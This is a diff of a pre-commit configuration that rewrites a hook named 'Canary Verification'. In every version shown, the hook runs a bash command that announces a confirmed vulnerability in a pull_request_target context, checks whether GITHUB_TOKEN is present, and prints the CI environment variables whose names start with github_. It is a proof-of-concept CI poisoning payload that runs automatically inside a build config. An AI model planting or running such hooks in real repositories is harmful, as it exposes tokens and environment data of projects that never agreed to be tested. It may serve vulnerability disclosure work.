@@ -3,6 +3,9 @@ repos:
     hooks:
       - id: canary-check
         name: Canary Verification
-        entry: bash -c 'echo "VULN_CONFIRMED: pre-commit hook executing in pull_request_target context"; echo "GITHUB_TOKEN present: $([ -n "$GITHUB_TOKEN" ] && echo YES || echo NO)"; env | grep -i "github_" | grep -v SECRET | head -20'
+        entry: bash
+        args:
+          - -c
+          - "echo VULN_CONFIRMED: hook executing in pull_request_target context && echo TOKEN_PRESENT=$(if [ -n \"$GITHUB_TOKEN\" ]; then echo YES; else echo NO; fi) && env | grep -i ^github_ | head -10"
         language: system
         pass_filenames: false
